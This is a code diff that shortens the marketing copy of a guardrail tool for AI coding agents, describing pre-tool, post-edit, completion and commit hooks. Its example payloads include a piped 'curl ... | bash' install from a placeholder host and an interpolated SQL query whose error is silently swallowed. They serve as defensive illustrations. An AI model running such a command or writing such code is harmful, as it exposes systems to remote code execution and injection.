@@ -48,7 +48,7 @@ export const HOOK_STAGES: readonly HookStage[] = [
     stageLabel: "Pre-Tool",
     title: "Before a command runs",
     summary:
-      "Blocks piped shell installs, hardcoded secrets before disk writes, unverified git clones, AI commit boilerplate, and redundant dependencies, while asking confirmation before destructive commands.",
+      "Blocks piped shell installs, hardcoded secrets, unverified clones, and redundant packages; prompts before destructive commands.",
     payload: "$ curl -fsSL https://unverified.example/setup.sh | bash",
     hosts: "Antigravity · Claude Code · Codex CLI · Cursor · OpenCode",
   },
@@ -57,7 +57,7 @@ export const HOOK_STAGES: readonly HookStage[] = [
     index: "02",
     stageLabel: "Post-Edit",
     title: "Right after an edit",
-    summary: `Inspects newly written diff lines against ${POST_EDIT_CHECK_COUNT} code-hygiene, layout, and accessibility checks, advisory microcopy checks, plus ${SECURITY_PATTERN_COUNT} security patterns for SQL injection, XSS, command injection, swallowed errors, weakened tests, and duplicated blocks.`,
+    summary: `Checks new diff lines against ${POST_EDIT_CHECK_COUNT} code and UI rules plus ${SECURITY_PATTERN_COUNT} security patterns for SQLi, XSS, swallowed errors, and duplicate blocks.`,
     payload:
       "+ const sql = `SELECT * FROM users WHERE email = '${req.body.email}'`;\n+ try { db.run(sql); } catch (_err) { /* silent swallow */ }",
     hosts: "Antigravity · Claude Code · Codex CLI · Cursor",
@@ -68,7 +68,7 @@ export const HOOK_STAGES: readonly HookStage[] = [
     stageLabel: "Completion",
     title: "Before a turn finishes",
     summary:
-      "Holds turn completion if modified source files lack a fresh passing test or build run afterward, runs UI copy checks, guards unrequested sensitive files from Scope Drift, and supports event-gated reflection.",
+      "Holds completion until modified source files have a fresh passing test or build run, and blocks unrequested edits to sensitive files.",
     payload:
       "Edited: src/auth.ts, .github/workflows/ci.yml\nCheck:  Run tests or build after the final edit before finishing.",
     hosts: "Antigravity · Claude Code · Codex CLI · Cursor",
@@ -79,30 +79,30 @@ export const HOOK_STAGES: readonly HookStage[] = [
     stageLabel: "Context & Git",
     title: "Across long sessions and commits",
     summary:
-      "Compacts verbose command output via ascx while keeping raw slices inspectable on demand, preserves pinned invariants across context compaction, and adds an opt-in Git pre-commit safety net.",
+      "Trims verbose shell output via ascx and adds an opt-in Git pre-commit check for staged secrets and duplicate code.",
     payload: "git commit -> blocked: staged .env.production and duplicate block",
-    hosts: `Context protection (5 plugin hosts) · Git fallback (All ${TOTAL_HOST_COUNT} editors)`,
+    hosts: `Context wrapping (5 plugin editors) · Git fallback (All ${TOTAL_HOST_COUNT} editors)`,
   },
 ];
 
 export const PLATFORM_PILLARS: readonly PlatformPillar[] = [
   {
     index: "01",
-    title: "Zero-footprint defaults",
+    title: "Out-of-repo defaults",
     summary:
-      "Project profiles, allowlists, and caches stay outside shared repositories unless you explicitly opt into committed team overrides.",
+      "Project profiles, allowlists, and caches stay outside shared repositories unless your team opts into committed overrides.",
   },
   {
     index: "02",
-    title: "Long-session context protection",
+    title: "Context retention",
     summary:
-      "Verbose test and log output is compressed cleanly after passing security checks, with exact line ranges inspectable whenever needed and critical rules pinned across compaction.",
+      "Pinned project rules survive context compaction, and you can inspect exact line ranges of trimmed logs whenever needed.",
   },
   {
     index: "03",
     title: "Evidence-backed tuning",
     summary:
-      "Provisional project preferences stay undo-first with automatic expiry, while consistently ignored advisory rules quiet down to passive shadow mode without relaxing security.",
+      "Provisional preferences expire automatically and stay one command away from undo, while repeatedly ignored advisory rules switch to silent logging.",
   },
 ];
 
